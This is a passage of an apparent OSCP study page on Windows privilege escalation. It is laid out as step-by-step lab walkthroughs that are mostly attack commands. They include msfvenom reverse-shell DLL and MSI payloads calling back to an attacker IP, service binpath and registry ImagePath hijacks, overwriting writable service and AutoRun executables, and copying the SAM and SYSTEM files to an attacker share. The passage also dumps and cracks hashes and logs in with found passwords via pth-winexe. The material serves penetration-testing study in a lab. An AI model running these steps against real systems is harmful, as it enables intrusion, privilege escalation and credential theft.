+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">cd</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/wesng"</span></span>
+<span class="line"><span style="color:#6F42C1">python3</span><span style="color:#032F62"> wes.py</span><span style="color:#005CC5"> --update</span></span>
+<span class="line"><span style="color:#6F42C1">python3</span><span style="color:#032F62"> wes.py</span><span style="color:#032F62"> /PATH/systeminfo.txt</span><span style="color:#005CC5"> --impact</span><span style="color:#032F62"> "Elevation of Privilege"</span><span style="color:#005CC5"> --exploits-only</span></span>
+</code></pre>
+<p><code>--update</code> needs Internet access; the analysis uses the downloaded definitions. This filter prioritizes published exploit leads, not every possible vulnerability. Verify the actual build, architecture, KBs and affected component against the vendor advisory. A missing-patch result or an exploit link does not confirm applicability.</p>
+<details id="note-option-5">
+<summary>Obtain WES-NG or check patch supersedence online</summary>
+<p>Obtain the source using the <a href="#setup-windows-exploit-suggester-next-generation">WES-NG preparation entry</a>.</p>
+<p>From that directory, use Microsoft's online Update Catalog to reduce supersedence false positives:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">python3</span><span style="color:#032F62"> wes.py</span><span style="color:#032F62"> /PATH/systeminfo.txt</span><span style="color:#005CC5"> --impact</span><span style="color:#032F62"> "Elevation of Privilege"</span><span style="color:#005CC5"> --exploits-only</span><span style="color:#005CC5"> --muc-lookup</span></span>
+</code></pre>
+<p>Requires Internet access. A failed lookup or an incomplete host inventory is inconclusive. See <a href="https://github.com/bitsadmin/wesng/blob/master/CMDLINE.md">WES-NG options</a> and <a href="https://github.com/bitsadmin/wesng/wiki/Eliminating-false-positives">false-positive guidance</a>.</p>
+</details>
+<details id="note-option-6">
+<summary>Watson for an explicitly supported older Windows build</summary>
+<p><a href="https://github.com/rasta-mouse/Watson">Watson</a> is a target-side .NET alternative for its documented Windows 10 releases through 2004 and Server 2016/2019. Use a reviewed build only when that coverage matches the target:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#24292E">.\</span><span style="color:#005CC5">Watson.exe</span></span>
+</code></pre>
+<p>Treat reported CVEs as candidates and check current supersedence; this is not a modern, universal Windows checker or a mandatory second pass after WES-NG.</p>
+</details>
+<details id="note-option-7">
+<summary>Legacy Windows exploit collection and retained CVE example</summary>
+<p>The <a href="https://github.com/SecWiki/windows-kernel-exploits">Windows kernel exploit collection</a> is a legacy source index. The existing example is <a href="https://github.com/SecWiki/windows-kernel-exploits/tree/master/CVE-2018-8120">CVE-2018-8120</a>, with an <a href="https://github.com/SecWiki/windows-kernel-exploits/blob/master/CVE-2018-8120/x64.exe">x64 artifact</a>. Match affected builds and architecture, inspect original source and compilation requirements, and verify the resulting identity; do not select or execute a binary solely because a suggester lists a CVE. Use the <a href="/oscp/reference/03-initial-access/06-public-exploit-adaptation/#record-the-candidate">existing exploit review/adaptation procedure</a>.</p>
+</details>
+<h2 id="service-exploits"><mark style="color:red;">Service Exploits</mark></h2>
+<p>Before changing a candidate, distinguish service-object rights from executable/directory rights:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="powershell"><code><span class="line"><span style="color:#005CC5">sc.exe</span><span style="color:#24292E"> qc SERVICE</span></span>
+<span class="line"><span style="color:#005CC5">sc.exe</span><span style="color:#24292E"> sdshow SERVICE</span></span>
+<span class="line"><span style="color:#24292E">icacls </span><span style="color:#032F62">"C:\PATH\service.exe"</span></span>
+<span class="line"><span style="color:#24292E">icacls </span><span style="color:#032F62">"C:\PATH"</span></span>
+</code></pre>
+<p>Read the run-as account and executable/arguments, then identify the exact writable object and a usable execution trigger. <code>SERVICE_CHANGE_CONFIG</code>, file-write access and start/stop rights are separate permissions. A space in an unquoted path matters only when a candidate executable prefix can be placed and a more privileged service executes it. A running locked binary may remain unreplacable, and a replacement does not change the running process until a valid restart/trigger. Use the matching method below; do not assume reboot or service control is available. <a href="https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights">Service access rights</a>.</p>
+<p>Query the configuration of a service:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc.exe qc &#x3C;name></span></span>
+</code></pre>
+<p>Query the current status of a service:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc.exe query &#x3C;name></span></span>
+</code></pre>
+<p>Modify a configuration option of a service:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc.exe config &#x3C;name> &#x3C;option>= &#x3C;value></span></span>
+</code></pre>
+<p>Start/Stop a service:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>sc.exe start SERVICE</span></span>
+<span class="line"><span>sc.exe stop SERVICE</span></span>
+</code></pre>
+<p>You could also need to reboot restart the machine to restart the service:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>shutdown /r /t 0</span></span>
+</code></pre>
+<h3 id="insecure-service-permissions"><mark style="color:blue;">Insecure Service Permissions</mark></h3>
+<p>Each service has an ACL which defines certain service-specific permissions:</p>
+<ol>
+<li>Some permissions are innocuous (e.g. SERVICE_QUERY_CONFIG, SERVICE_QUERY_STATUS).</li>
+<li>Some may be useful (e.g. SERVICE_STOP, SERVICE_START). </li>
+<li>Some are dangerous (e.g. SERVICE_CHANGE_CONFIG, SERVICE_ALL_ACCESS)</li>
+</ol>
+<blockquote>
+<p><strong>Note:</strong>
+Be cautious of <strong>potential rabbit holes</strong> when attempting to escalate privileges. For instance, if you can modify the configuration of a service but are unable to start or stop it, it's possible that you may not be able to escalate privileges.</p>
+</blockquote>
+<p>If our user has permission to change the configuration of a service which runs with SYSTEM privileges, we can change the executable the service uses to one of our own.</p>
+<ol>
+<li>Run winPEAS to check for service misconfigurations:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor servicesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Note that we can modify the “daclsvc” service.</li>
+<li>We can confirm this with accesschk.exe:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -uwcqv user daclsvc</span></span>
+</code></pre>
+<ol start="4">
+<li>Check the current configuration of the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc qc daclsvc</span></span>
+</code></pre>
+<ol start="5">
+<li>Check the current status of the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc query daclsvc</span></span>
+</code></pre>
+<ol start="6">
+<li>Reconfigure the service to use our reverse shell executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc config daclsvc binpath="\"C:\PrivEsc\reverse.exe\""</span></span>
+</code></pre>
+<ol start="7">
+<li>Start a listener on Kali, and then start the service to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net start daclsvc</span></span>
+</code></pre>
+<ol start="8">
+<li>You could also need to reboot the machine to restart the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>shutdown /r /t 0</span></span>
+</code></pre>
+<h3 id="unquoted-service-path"><mark style="color:blue;">Unquoted Service Path</mark></h3>
+<ol>
+<li>Run winPEAS to check for service misconfigurations:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor servicesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Note that the “unquotedsvc” service has an unquoted path that also contains spaces: C:\Program Files\Unquoted Path Service\Common Files\unquotedpathservice.exe</li>
+<li>Confirm this using sc:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc qc unquotedsvc</span></span>
+</code></pre>
+<ol start="4">
+<li>Use accesschk.exe to check for write permissions:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -uwdq C:\</span></span>
+<span class="line"><span>> .\accesschk.exe /accepteula -uwdq "C:\Program Files\"</span></span>
+<span class="line"><span>> .\accesschk.exe /accepteula -uwdq "C:\Program Files\Unquoted Path Service\"</span></span>
+</code></pre>
+<ol start="5">
+<li>Copy the reverse shell executable and rename it appropriately:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy C:\PrivEsc\reverse.exe "C:\Program Files\Unquoted Path Service\Common.exe"</span></span>
+</code></pre>
+<ol start="6">
+<li>Start a listener on Kali, and then start the service to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net start unquotedsvc</span></span>
+</code></pre>
+<ol start="7">
+<li>You could also need to reboot the machine to restart the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>shutdown /r /t 0</span></span>
+</code></pre>
+<h3 id="weak-registry-permissions"><mark style="color:blue;">Weak Registry Permissions</mark></h3>
+<p>The Windows registry stores entries for each service. Since registry entries can have ACLs, if the ACL is misconfigured, it may be possible to modify a service’s configuration even if we cannot modify the service directly.</p>
+<ol>
+<li>Run winPEAS to check for service misconfigurations:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor servicesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Note that the “regsvc” service has a weak registry entry. We can confirm this with PowerShell:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> powershell -exec bypass</span></span>
+</code></pre>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>PS> Get-Acl HKLM:\System\CurrentControlSet\Services\regsvc | Format-List</span></span>
+</code></pre>
+<ol start="3">
+<li>Alternatively accesschk.exe can be used to confirm:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -uvwqk HKLM\System\CurrentControlSet\Services\regsvc</span></span>
+</code></pre>
+<ol start="4">
+<li>Overwrite the ImagePath registry key to point to our reverse shell executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> reg add HKLM\SYSTEM\CurrentControlSet\services\regsvc /v ImagePath /t REG_EXPAND_SZ /d C:\PrivEsc\reverse.exe /f</span></span>
+</code></pre>
+<ol start="5">
+<li>Start a listener on Kali, and then start the service to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net start regsvc</span></span>
+</code></pre>
+<ol start="6">
+<li>You could also need to reboot the machine to restart the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>shutdown /r /t 0</span></span>
+</code></pre>
+<h3 id="insecure-service-executables"><mark style="color:blue;">Insecure Service Executables</mark></h3>
+<ol>
+<li>Run winPEAS to check for service misconfigurations:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor servicesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Query the "filepermsvc" service and note that it runs with SYSTEM privileges (SERVICE_START_NAME).</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc qc filepermsvc</span></span>
+</code></pre>
+<ol start="3">
+<li>Note that the “filepermsvc” service has an executable which appears to be writable by everyone. We can confirm this with accesschk.exe:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -quvw "C:\Program Files\File Permissions Service\filepermservice.exe"</span></span>
+</code></pre>
+<ol start="4">
+<li>Let's check if we can start and stop the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -uvqc filepermsvc</span></span>
+</code></pre>
+<ol start="5">
+<li>Create a backup of the original service executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy "C:\Program Files\File Permissions Service\filepermservice.exe" C:\Temp</span></span>
+</code></pre>
+<ol start="6">
+<li>Copy the reverse shell executable to overwrite the service executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy /Y C:\PrivEsc\reverse.exe "C:\Program Files\File Permissions Service\filepermservice.exe"</span></span>
+</code></pre>
+<ol start="7">
+<li>Start a listener on Kali, and then start the service to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net start filepermsvc</span></span>
+</code></pre>
+<ol start="8">
+<li>You could also need to reboot the machine to restart the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>shutdown /r /t 0</span></span>
+</code></pre>
+<h3 id="dll-hijacking"><mark style="color:blue;">DLL Hijacking</mark></h3>
+<ol>
+<li>Use winPEAS to enumerate non-Windows services:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor servicesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Note that the C:\Temp directory is writable and in the PATH. Start by enumerating which of these services our user has stop and start access to:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -uvqc user dllsvc</span></span>
+</code></pre>
+<ol start="3">
+<li>The “dllsvc” service is vulnerable to DLL Hijacking. According to the winPEAS output, the service runs the dllhijackservice.exe executable. We can confirm this manually:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> sc qc dllsvc</span></span>
+</code></pre>
+<ol start="4">
+<li>Run Procmon64.exe with administrator privileges. Press Ctrl+L to open the Filter menu.</li>
+<li>Add a new filter on the Process Name matching dllhijackservice.exe.</li>
+<li>On the main screen, deselect registry activity and network activity.</li>
+<li>Start the service:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net start dllsvc</span></span>
+</code></pre>
+<ol start="8">
+<li>Back in Procmon, note that a number of “NAME NOT FOUND” errors appear, associated with the hijackme.dll file.</li>
+<li>At some point, Windows tries to find the file in the C:\Temp directory, which as we found earlier, is writable by our user.</li>
+<li>On Kali, generate a reverse shell DLL named hijackme.dll:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.11 LPORT=53 -f dll -o hijackme.dll</span></span>
+</code></pre>
+<ol start="11">
+<li>Copy the DLL to the Windows VM and into the C:\Temp directory. Start a listener on Kali and then stop/start the service to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> net stop dllsvc</span></span>
+<span class="line"><span>> net start dllsvc</span></span>
+</code></pre>
+<h2 id="registry-exploits-"><mark style="color:red;">Registry Exploits</mark> <a href="#registry" id="registry"></a></h2>
+<h3 id="autoruns"><mark style="color:blue;">AutoRuns</mark></h3>
+<p>Windows can be configured to run commands at startup, with elevated privileges. These “AutoRuns” are configured in the Registry. If you are able to write to an AutoRun executable, and are able to restart the system (or wait for it to be restarted) you may be able to escalate privileges.</p>
+<ol>
+<li>Use winPEAS to check for writable AutoRun executables:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor applicationsinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>Alternatively, we could manually enumerate the AutoRun executables:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run</span></span>
+</code></pre>
+<ol start="3">
+<li>and then use accesschk.exe to verify the permissions on each one:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\accesschk.exe /accepteula -wvu "C:\Program Files\Autorun Program\program.exe"</span></span>
+</code></pre>
+<ol start="4">
+<li>The “C:\Program Files\Autorun Program\program.exe” AutoRun executable is writable by Everyone. Create a backup of the original:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy "C:\Program Files\Autorun Program\program.exe" C:\Temp</span></span>
+</code></pre>
+<ol start="5">
+<li>Copy our reverse shell executable to overwrite the AutoRun executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy /Y C:\PrivEsc\reverse.exe "C:\Program Files\Autorun Program\program.exe"</span></span>
+</code></pre>
+<ol start="6">
+<li>Start a listener on Kali, and then restart the Windows VM to trigger the exploit. Note that on Windows 10, the exploit appears to run with the privileges of the last logged on user, so log out of the “user” account and log in as the “admin” account first.</li>
+</ol>
+<h3 id="alwaysinstallelevated"><mark style="color:blue;">AlwaysInstallElevated</mark></h3>
+<p>MSI files are package files used to install applications. These files run with the permissions of the user trying to install them. Windows allows for these installers to be run with elevated (i.e. admin) privileges. If this is the case, we can generate a malicious MSI file which contains a reverse shell.</p>
+<p>The catch is that two Registry settings must be enabled for this to work.</p>
+<p>The “<strong>AlwaysInstallElevated</strong>” value must be set to 1 for both </p>
+<ol>
+<li>the <strong>local machine</strong>: HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer </li>
+<li>and the <strong>current user</strong>: HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer </li>
+</ol>
+<p>If either of these are missing or disabled, the exploit will not work.</p>
+<ol>
+<li>Use winPEAS to see if both registry values are set:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor windowscreds</span></span>
+</code></pre>
+<ol start="2">
+<li>Alternatively, verify the values manually:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</span></span>
+<span class="line"><span>> reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</span></span>
+</code></pre>
+<ol start="3">
+<li>Create a new reverse shell with msfvenom, this time using the msi format, and save it with the .msi extension:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.11 LPORT=53 -f msi -o reverse.msi</span></span>
+</code></pre>
+<ol start="4">
+<li>Copy the reverse.msi across to the Windows VM, start a listener on Kali, and run the installer to trigger the exploit:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> msiexec /quiet /qn /i C:\PrivEsc\reverse.msi</span></span>
+</code></pre>
+<h2 id="passwords"><mark style="color:red;">Passwords</mark></h2>
+<p>The following commands will search the registry for keys and values that contain “password”:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> reg query HKLM /f password /t REG_SZ /s</span></span>
+<span class="line"><span>> reg query HKCU /f password /t REG_SZ /s</span></span>
+</code></pre>
+<p>This usually generates a lot of results, so often it is more fruitful to look in known locations.</p>
+<ol>
+<li>Use winPEAS to check common password locations:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor filesinfo userinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>The results show both AutoLogon credentials and Putty session credentials for the admin user (admin/password123).</li>
+<li>We can verify these manually:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\winlogon"</span></span>
+<span class="line"><span>> reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s</span></span>
+</code></pre>
+<ol start="4">
+<li>Current Kali provides <code>pth-winexe</code> through the bundled <code>passing-the-hash</code> package. The following legacy client examples use that executable rather than assuming a separate <code>winexe</code> installation:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># pth-winexe -U 'admin%password123' //192.168.1.22 cmd.exe</span></span>
+</code></pre>
+<ol start="5">
+<li>We can also obtain a system shell using the admin user with winexe:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># pth-winexe -U 'admin%password123' --system //192.168.1.22 cmd.exe</span></span>
+</code></pre>
+<h3 id="saved-credentials"><mark style="color:blue;">Saved Credentials</mark></h3>
+<p>Windows has a runas command which allows users to run commands with the privileges of other users. This usually requires the knowledge of the other user’s password. However, Windows also allows users to save their credentials to the system, and these saved credentials can be used to bypass this requirement.</p>
+<ol>
+<li>Use winPEAS to check for saved credentials:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor cmd windowscreds</span></span>
+</code></pre>
+<ol start="2">
+<li>It appears that saved credentials for the admin user exist. </li>
+<li>We can verify this manually using the following command:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> cmdkey /list</span></span>
+</code></pre>
+<ol start="4">
+<li>If the saved credentials aren’t present, run the following script to refresh the credential:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> C:\PrivEsc\savecred.bat</span></span>
+</code></pre>
+<ol start="5">
+<li>We can use the saved credential to run any command as the admin user. Start a listener on Kali and run the reverse shell executable:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> runas /savecred /user:admin C:\PrivEsc\reverse.exe</span></span>
+</code></pre>
+<h3 id="searching-for-configuration-files"><mark style="color:blue;">Searching for Configuration Files</mark></h3>
+<p>Some administrators will leave configurations files on the system with passwords in them.</p>
+<p>Recursively search for files in the current directory with “pass” in the name, or ending in “.config”:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> dir /s *pass* == *.config</span></span>
+</code></pre>
+<p>Recursively search for files in the current directory that contain the word “password” and also end in either .xml, .ini, or .txt:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> findstr /si password *.xml *.ini *.txt</span></span>
+</code></pre>
+<ol>
+<li>Use winPEAS to search for common files which may contain credentials:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> .\winPEASx64.exe notcolor cmd searchfast filesinfo</span></span>
+</code></pre>
+<ol start="2">
+<li>The Unattend.xml file was found. View the contents:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> type C:\Windows\Panther\Unattend.xml</span></span>
+</code></pre>
+<ol start="3">
+<li>Found the credentials inside the file we can simply use winexe to spawn a shell as the admin user, or system</li>
+</ol>
+<h3 id="samsystem-files"><mark style="color:blue;">SAM/SYSTEM Files</mark></h3>
+<p>Windows stores password hashes in the Security Account Manager (SAM). The hashes are encrypted with a key which can be found in a file named SYSTEM. If you have the ability to read the SAM and SYSTEM files, you can extract the hashes.</p>
+<p>The SAM and SYSTEM files are located in the <strong>C:\Windows\System32\config</strong> directory. The files are locked while Windows is running. Backups of the files may exist in the following directories:</p>
+<ul>
+<li> C:\Windows\Repair</li>
+<li> C:\Windows\System32\config\RegBack</li>
+</ul>
+<ol>
+<li>Backups of the SAM and SYSTEM files can be found in C:\Windows\Repair and are readable by our user.</li>
+<li>Copy the files back to Kali:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>> copy C:\Windows\Repair\SAM \\192.168.1.11\tools\</span></span>
+<span class="line"><span>> copy C:\Windows\Repair\SYSTEM \\192.168.1.11\tools\</span></span>
+</code></pre>
+<p>We can also extract a copy of the SAM and SYSTEM files using reg.exe:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>reg save hklm\sam C:\temp\SAM</span></span>
+<span class="line"><span>reg save hklm\system C:\temp\SYSTEM</span></span>
+</code></pre>
+<ol start="3">
+<li>Starting with secretsdump.py (<strong>recommended</strong>), which is also part of the Impacket Suite of Tools, we can dump the NL and NTLM hashes using the following command:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># impacket-secretsdump -sam SAM -system SYSTEM LOCAL</span></span>
+</code></pre>
+<p>We can alternatively use samdump2 (<strong>not recommended</strong>) to dump the hashes the same way, the command is simply:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># samdump2 SYSTEM SAM</span></span>
+</code></pre>
+<ol start="4">
+<li>Run the pwdump tool against the SAM and SYSTEM files to extract the hashes:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># python3 creddump7/pwdump.py SYSTEM SAM</span></span>
+</code></pre>
+<ol start="5">
+<li>Crack the admin user hash using hashcat:</li>
+</ol>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span># hashcat -m 1000 --force a9fdfa038c4b75ebc76dc855dd74f0da /usr/share/wordlists/rockyou.txt</span></span>
+</code></pre>
+<h3 id="passing-the-hash"><mark style="color:blue;">Passing the Hash</mark></h3>
